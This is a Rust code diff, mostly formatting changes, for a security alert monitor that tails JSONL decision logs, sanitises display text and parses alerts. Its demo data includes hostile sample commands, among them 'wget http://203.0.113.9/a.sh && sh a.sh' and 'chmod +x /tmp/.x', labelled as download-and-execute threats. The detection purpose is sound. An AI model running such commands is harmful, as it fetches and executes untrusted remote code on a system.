@@ -83,7 +83,9 @@ pub fn display_safe(s: &str, max_chars: usize) -> String {
         out.push(match c {
             '\n' => '⏎',
             '\t' => ' ',
-            '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}' => '\u{FFFD}',
+            '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}' => {
+                '\u{FFFD}'
+            }
             c if c.is_control() => '\u{FFFD}',
             c => c,
         });
@@ -124,7 +126,11 @@ pub fn parse_line(line: &str) -> Result<Option<Alert>, serde_json::Error> {
     if l.decision == Decision::Allow {
         return Ok(None);
     }
-    let ts = l.timestamp.map(|v| v.as_str().map(str::to_owned).unwrap_or_else(|| v.to_string()));
+    let ts = l.timestamp.map(|v| {
+        v.as_str()
+            .map(str::to_owned)
+            .unwrap_or_else(|| v.to_string())
+    });
     Ok(Some(alert_from(&l.event, l.decision, ts)))
 }
 
@@ -158,8 +164,13 @@ fn newest_jsonl(dir: &Path) -> std::io::Result<Option<PathBuf>> {
         if path.extension().and_then(|e| e.to_str()) != Some("jsonl") {
             continue;
         }
-        let Ok(modified) = entry.metadata().and_then(|m| m.modified()) else { continue };
-        if best.as_ref().is_none_or(|(t, p)| (modified, &path) > (*t, p)) {
+        let Ok(modified) = entry.metadata().and_then(|m| m.modified()) else {
+            continue;
+        };
+        if best
+            .as_ref()
+            .is_none_or(|(t, p)| (modified, &path) > (*t, p))
+        {
             best = Some((modified, path));
         }
     }
@@ -180,7 +191,13 @@ const MAX_READ_PER_POLL: u64 = 1 << 20;
 
 impl LogTailer {
     pub fn new(dir: PathBuf) -> Self {
-        Self { dir, current: None, offset: 0, first_poll: true, malformed: 0 }
+        Self {
+            dir,
+            current: None,
+            offset: 0,
+            first_poll: true,
+            malformed: 0,
+        }
     }
 
     /// Returns new alerts and whether the log directory is readable.
@@ -202,7 +219,9 @@ impl LogTailer {
         }
         self.first_poll = false;
 
-        let Ok(mut f) = File::open(&newest) else { return (Vec::new(), true) };
+        let Ok(mut f) = File::open(&newest) else {
+            return (Vec::new(), true);
+        };
         let len = f.metadata().map(|m| m.len()).unwrap_or(0);
         if len < self.offset {
             self.offset = 0; // truncated
@@ -246,7 +265,12 @@ pub fn demo_alerts(n: usize) -> Alert {
             0.97,
             Decision::Alert(AlertLevel::High),
         ),
-        ("chmod +x /tmp/.x", ThreatTags::MULTI_STAGE, 0.45, Decision::Detonate),
+        (
+            "chmod +x /tmp/.x",
+            ThreatTags::MULTI_STAGE,
+            0.45,
+            Decision::Detonate,
+        ),
         (
             "wget http://203.0.113.9/a.sh && sh a.sh",
             ThreatTags::DOWNLOAD_EXEC,
@@ -282,7 +306,11 @@ mod tests {
 
     #[test]
     fn parse_skips_allow_and_reports_malformed() {
-        assert!(parse_line(&line(1, "id", Decision::Allow)).unwrap().is_none());
+        assert!(
+            parse_line(&line(1, "id", Decision::Allow))
+                .unwrap()
+                .is_none()
+        );
         let a = parse_line(&line(2, "id", Decision::Alert(AlertLevel::High)))
             .unwrap()
             .unwrap();
@@ -368,7 +396,11 @@ mod tests {
 
         // rotation: a newer file takes over
         std::thread::sleep(std::time::Duration::from_millis(1100));
-        std::fs::write(dir.path().join("b.jsonl"), format!("{}\n", line(9, "y", Decision::Detonate))).unwrap();
+        std::fs::write(
+            dir.path().join("b.jsonl"),
+            format!("{}\n", line(9, "y", Decision::Detonate)),
+        )
+        .unwrap();
         let (got, _) = t.poll();
         assert_eq!(got.len(), 1);
         assert_eq!(got[0].id, 9);
